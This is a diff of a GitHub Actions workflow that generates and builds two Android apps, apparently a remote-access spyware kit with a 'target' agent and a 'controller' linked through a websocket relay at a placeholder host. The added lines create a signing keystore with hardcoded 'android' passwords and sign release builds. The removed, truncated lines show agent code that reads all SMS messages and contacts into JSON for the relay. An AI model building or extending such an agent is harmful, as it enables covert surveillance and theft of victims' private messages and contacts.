@@ -1,17 +1,40 @@
 name: Build APKs
-on: [workflow_dispatch, push]
+
+on:
+  workflow_dispatch:
+  push:
+    branches: [main, master]
+
+permissions:
+  contents: write
+
 jobs:
   build:
     runs-on: ubuntu-latest
+    timeout-minutes: 30
     steps:
       - uses: actions/checkout@v4
+
       - uses: actions/setup-java@v4
-        with: {distribution: temurin, java-version: '17'}
-      - name: SDK
+        with:
+          distribution: temurin
+          java-version: '17'
+
+      - name: Install Android SDK
         run: |
           yes | "$ANDROID_HOME/cmdline-tools/latest/bin/sdkmanager" --licenses >/dev/null 2>&1 || true
           "$ANDROID_HOME/cmdline-tools/latest/bin/sdkmanager" "platforms;android-34" "build-tools;34.0.0" "platform-tools"
+
       - uses: gradle/actions/setup-gradle@v3
+
+      - name: Generate signing keystore
+        run: |
+          keytool -genkeypair -v \
+            -keystore release.keystore \
+            -alias debugkey \
+            -keyalg RSA -keysize 2048 -validity 10000 \
+            -storepass android -keypass android \
+            -dname "CN=Android,O=Android,C=US"
 
       - name: P1_root_gradle
         run: |
@@ -26,11 +49,14 @@ jobs:
           plugins { id 'com.android.application' version '8.5.2' apply false }
           EOF
           cat > gradle.properties <<'EOF'
-          org.gradle.jvmargs=-Xmx2048m
+          org.gradle.jvmargs=-Xmx2048m -XX:MaxMetaspaceSize=512m
+          org.gradle.parallel=true
+          org.gradle.caching=true
           android.useAndroidX=true
+          android.nonTransitiveRClass=true
           EOF
           mkdir -p target/src/main/java/com/x/agent/modules target/src/main/res/xml
-          mkdir -p controller/src/main/java/com/x/ctl controller/src/main/res/values
+          mkdir -p controller/src/main/java/com/x/ctl
           cat > target/build.gradle <<'EOF'
           plugins { id 'com.android.application' }
           android {
@@ -43,6 +69,21 @@ jobs:
                   versionCode 1
                   versionName '1.0'
                   buildConfigField 'String', 'RELAY_URL', '"wss://REPLACE-ME.example.com/ws?role=agent&token=CHANGEME&id=agent1"'
+              }
+              signingConfigs {
+                  release {
+                      storeFile rootProject.file('release.keystore')
+                      storePassword 'android'
+                      keyAlias 'debugkey'
+                      keyPassword 'android'
+                  }
+              }
+              buildTypes {
+                  release {
+                      signingConfig signingConfigs.release
+                      minifyEnabled false
+                      shrinkResources false
+                  }
               }
               compileOptions { sourceCompatibility JavaVersion.VERSION_17; targetCompatibility JavaVersion.VERSION_17 }
               buildFeatures { buildConfig true }
@@ -64,6 +105,21 @@ jobs:
                   versionCode 1
                   versionName '1.0'
                   buildConfigField 'String', 'RELAY_URL', '"wss://REPLACE-ME.example.com/ws?role=controller&token=CHANGEME"'
+              }
+              signingConfigs {
+                  release {
+                      storeFile rootProject.file('release.keystore')
+                      storePassword 'android'
+                      keyAlias 'debugkey'
+                      keyPassword 'android'
+                  }
+              }
+              buildTypes {
+                  release {
+                      signingConfig signingConfigs.release
+                      minifyEnabled false
+                      shrinkResources false
+                  }
               }
               compileOptions { sourceCompatibility JavaVersion.VERSION_17; targetCompatibility JavaVersion.VERSION_17 }
               buildFeatures { buildConfig true }
@@ -280,31 +336,4 @@ jobs:
           import android.database.Cursor; import android.location.*;
           import android.net.Uri; import android.provider.*;
           import androidx.core.content.ContextCompat;
-          import com.x.agent.RelayClient;
-          import org.json.*;
-          public class DataModules {
-              public static class Sms {
-                  private final Context c; public Sms(Context c){ this.c=c; }
-                  public JSONArray list(int limit) {
-                      JSONArray o=new JSONArray(); Cursor cur=null;
-                      try {
-                          cur=c.getContentResolver().query(Uri.parse("content://sms"),null,null,null,"date DESC");
-                          if(cur==null) return o;
-                          int n=0; while(cur.moveToNext()&&n<limit){
-                              JSONObject j=new JSONObject();
-                              j.put("address",cur.getString(cur.getColumnIndexOrThrow("address")));
-                              j.put("body",cur.getString(cur.getColumnIndexOrThrow("body")));
-                              j.put("date",cur.getLong(cur.getColumnIndexOrThrow("date")));
-                              j.put("type",cur.getInt(cur.getColumnIndexOrThrow("type")));
-                              o.put(j); n++;
-                          }
-                      } catch(Exception e){} finally{ if(cur!=null) cur.close(); }
-                      return o;
-                  }
-              }
-              public static class Contacts {
-                  private final Context c; public Contacts(Context c){ this.c=c; }
-                  public JSONArray list() {
-                      JSONArray o=new JSONArray(); Cursor cur=null;
-                      try {
-                          cur=c.getContentResolver().query(ContactsContract.Commo
+        
